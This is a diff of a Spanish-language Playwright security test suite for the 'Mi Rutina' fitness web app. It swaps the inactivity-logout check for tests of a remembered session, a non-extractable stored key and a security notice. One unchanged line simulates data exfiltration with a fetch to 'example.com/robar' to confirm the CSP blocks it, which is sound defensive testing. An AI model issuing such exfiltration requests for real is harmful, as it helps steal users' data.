@@ -1,5 +1,5 @@
 // Pruebas de seguridad de Mi Rutina web: datos cifrados, sin correo/celular a la vista, migración de
-// datos antiguos, CSP que bloquea código inyectado, cierre por inactividad y huellas de la CSP al día.
+// datos antiguos, CSP que bloquea código inyectado, sesión recordada (hasta «Cerrar sesión») con aviso de seguridad y huellas de la CSP al día.
 const { chromium } = require('playwright');
 const fs = require('fs'), path = require('path');
 const { politica } = require('../herramientas/actualizar-seguridad.js');
@@ -20,13 +20,13 @@ module.exports = async (BASE, FOTOS) => {
   // 2. Datos cifrados y sin correo a la vista
   const ctx = await b.newContext(); const p = await ctx.newPage(); const errores = [];
   p.on('pageerror', (e) => errores.push(e.message));
-  await p.goto(BASE + '/');
+  await p.goto(BASE + '/'); await p.waitForSelector('#vista > *');
   await p.fill('#acceso', 'privado.total@correo.cl'); await p.click('#formAcceso button[type=submit]');
   await p.fill('#clave', 'Secreta2026x'); await p.fill('#clave2', 'Secreta2026x');
   for (const c of ['#cEdad', '#cTerminos', '#cSalud']) await p.check(c);
   await p.click('#formCrear button[type=submit]'); await p.waitForSelector('#codigoMostrado');
   const codigo = await p.textContent('#codigoMostrado');
-  await p.click('[data-action=codigo-listo]'); await p.waitForFunction(() => estado !== null); await p.waitForSelector('[data-tour=saltar]'); await p.click('[data-tour=saltar]');
+  await p.click('[data-action=codigo-listo]'); await p.waitForFunction(() => estado !== null); await p.click('.aviso-sesion #mSi'); await p.waitForSelector('[data-tour=saltar]'); await p.click('[data-tour=saltar]');
   await p.evaluate(() => { estado.usuario.nombre = 'Valentina'; estado.usuario.apellido = 'Secreta'; estado.usuario.peso = 61.5;
     estado.rutinas.push({ nombre: 'RUTINA PRIVADA', objetivo: 'X', ejercicios: [{ grupo: 'G', nombre: 'SENTADILLA BULGARA', series: 3, objetivo: '10' }] }); return guardar(); });
   const almacenado = await p.evaluate(() => Object.keys(localStorage).map((k) => k + '=' + localStorage.getItem(k)).join('\n'));
@@ -40,7 +40,7 @@ module.exports = async (BASE, FOTOS) => {
   const pantalla = await p.textContent('.acceso');
   ok('La pantalla de inicio no muestra los perfiles guardados', !(await p.$('.perfil-btn, .perfiles')) && !pantalla.includes('p•••@correo.cl') && !pantalla.includes('privado.total') && !pantalla.includes('Perfiles en este dispositivo'));
   await entrarCon(p, 'privado.total@correo.cl');
-  await p.fill('#clave', 'Secreta2026x'); await p.click('#formEntrar button[type=submit]'); await p.waitForFunction(() => estado !== null);
+  await p.fill('#clave', 'Secreta2026x'); await p.click('#formEntrar button[type=submit]'); await p.waitForFunction(() => estado !== null); await p.click('.aviso-sesion #mSi');
   ok('Con la contraseña se recuperan los datos', await p.evaluate(() => estado.usuario.nombre === 'Valentina' && estado.rutinas.length === 1));
 
   // 4. Recuperar con el código mantiene los datos
@@ -48,7 +48,7 @@ module.exports = async (BASE, FOTOS) => {
   await p.click('[data-action=olvide-clave]');
   await p.fill('#codigoRec', codigo); await p.fill('#clave', 'NuevaLlave77'); await p.fill('#clave2', 'NuevaLlave77');
   await p.click('#formRecuperar button[type=submit]'); await p.waitForSelector('#codigoMostrado');
-  await p.click('[data-action=codigo-listo]'); await p.waitForFunction(() => estado !== null);
+  await p.click('[data-action=codigo-listo]'); await p.waitForFunction(() => estado !== null); await p.click('.aviso-sesion #mSi');
   ok('Con el código de recuperación también se recuperan los datos', await p.evaluate(() => estado.usuario.peso === 61.5));
 
   // 5. La CSP bloquea código inyectado
@@ -62,15 +62,43 @@ module.exports = async (BASE, FOTOS) => {
   const salida = await p.evaluate(async () => { try { await fetch('https://example.com/robar?d=1'); return 'enviado'; } catch (e) { return 'bloqueado'; } });
   ok('La CSP bloquea enviar datos a otros servidores', salida === 'bloqueado');
 
-  // 6. Cierre por inactividad
-  await p.evaluate(() => { ultimaActividad = Date.now() - 21 * 60 * 1000; });
-  await p.waitForFunction(() => estado === null, null, { timeout: 40000 }).catch(() => {});
-  ok('La sesión se cierra sola tras 20 minutos sin uso', await p.evaluate(() => estado === null && !!document.getElementById('acceso')));
+  // 6. La sesión queda abierta aunque se cierre la app, hasta tocar «Cerrar sesión»
+  await p.reload(); await p.waitForFunction(() => estado !== null, null, { timeout: 8000 }).catch(() => {});
+  ok('Al volver a abrir la app, la sesión sigue abierta (sin pedir contraseña)', await p.evaluate(() => estado !== null && !document.getElementById('acceso')));
+  ok('Al reabrir no repite el aviso de seguridad', !(await p.$('.aviso-sesion')));
+  ok('La llave recordada no se puede exportar ni leer', await p.evaluate(async () => {
+    const db = await new Promise((r) => { const q = indexedDB.open('mirutina-sesion', 1); q.onsuccess = () => r(q.result); });
+    const g = await new Promise((r) => { const q = db.transaction('sesion').objectStore('sesion').get('actual'); q.onsuccess = () => r(q.result); }); db.close();
+    if (!g || !(g.llave instanceof CryptoKey) || g.llave.extractable) return false;
+    try { await crypto.subtle.exportKey('raw', g.llave); return false; } catch (e) { return true; } }));
+  ok('Lo guardado en el navegador sigue cifrado', await p.evaluate(() => { const t = Object.keys(localStorage).map((k) => localStorage.getItem(k)).join(' '); return !t.includes('privado.total') && !t.includes('SENTADILLA'); }));
+  ok('Ya no se cierra sola por inactividad', await p.evaluate(() => typeof bloquearPorInactividad === 'undefined' && typeof INACTIVIDAD_MS === 'undefined'));
+  const hoja = await p.evaluate(() => { document.dispatchEvent(new Event('visibilitychange')); return estado !== null; });
+  ok('Pasar a segundo plano no cierra la sesión', hoja);
+
+  // «Cerrar sesión» sí la cierra y olvida la llave
+  await p.locator('[data-action=salir]').first().click(); await p.click('#mSi'); await p.waitForFunction(() => estado === null);
+  await p.reload(); await p.waitForTimeout(500);
+  ok('Tras «Cerrar sesión», al reabrir pide correo y contraseña', await p.isVisible('#acceso') && await p.evaluate(() => estado === null));
+  ok('Al cerrar sesión se borra la llave recordada', await p.evaluate(async () => {
+    const db = await new Promise((r) => { const q = indexedDB.open('mirutina-sesion', 1); q.onsuccess = () => r(q.result); });
+    const g = await new Promise((r) => { const q = db.transaction('sesion').objectStore('sesion').get('actual'); q.onsuccess = () => r(q.result); }); db.close(); return g === undefined; }));
+
+  // Aviso de seguridad al iniciar sesión
+  await entrarCon(p, 'privado.total@correo.cl'); await p.fill('#clave', 'NuevaLlave77'); await p.click('#formEntrar button[type=submit]');
+
+  await p.waitForSelector('.aviso-sesion');
+  const textoAviso = await p.textContent('.aviso-sesion');
+  ok('Al iniciar sesión muestra el aviso de seguridad', textoAviso.includes('Tu sesión queda abierta') && textoAviso.includes('bloqueo de pantalla') && textoAviso.includes('Cerrar sesión'));
+  ok('El aviso deja el foco en «Entendido»', await p.evaluate(() => document.activeElement.id === 'mSi'));
+  await p.screenshot({ path: FOTOS + '/70-aviso-sesion.png' });
+  await p.keyboard.press('Enter');
+  ok('«Entendido» cierra el aviso y deja la app lista', !(await p.$('.aviso-sesion')) && await p.evaluate(() => estado !== null));
   ok('Sin errores de JavaScript', !errores.length, errores.join(' | '));
 
   // 7. Migración de datos de la versión anterior (sin cifrar y con el correo a la vista)
   const vieja = await b.newContext(); const pv = await vieja.newPage();
-  await pv.goto(BASE + '/');
+  await pv.goto(BASE + '/'); await pv.waitForSelector('#vista > *');
   await pv.evaluate(async () => {
     const sal = crypto.getRandomValues(new Uint8Array(16));
     const k = await crypto.subtle.importKey('raw', new TextEncoder().encode('Antigua2026'), 'PBKDF2', false, ['deriveBits']);
@@ -86,7 +114,7 @@ module.exports = async (BASE, FOTOS) => {
   await pv.waitForSelector('#formEntrar'); await pv.fill('#clave', 'Antigua2026'); await pv.click('#formEntrar button[type=submit]');
   await pv.waitForSelector('#codigoMostrado');
   ok('Perfil antiguo: al entrar recibe un código de recuperación nuevo', /^[A-Z2-9]{4}-/.test(await pv.textContent('#codigoMostrado')));
-  await pv.click('[data-action=codigo-listo]'); await pv.waitForFunction(() => estado !== null);
+  await pv.click('[data-action=codigo-listo]'); await pv.waitForFunction(() => estado !== null); await pv.click('.aviso-sesion #mSi');
   await pv.evaluate(() => colaGuardado); // espera el primer guardado cifrado
   const despues = await pv.evaluate(() => Object.values(localStorage).join('\n'));
   ok('Perfil antiguo: sus datos se conservan', await pv.evaluate(() => estado.usuario.nombre === 'Rodrigo' && estado.rutinas[0].nombre === 'PIERNA VIEJA'));
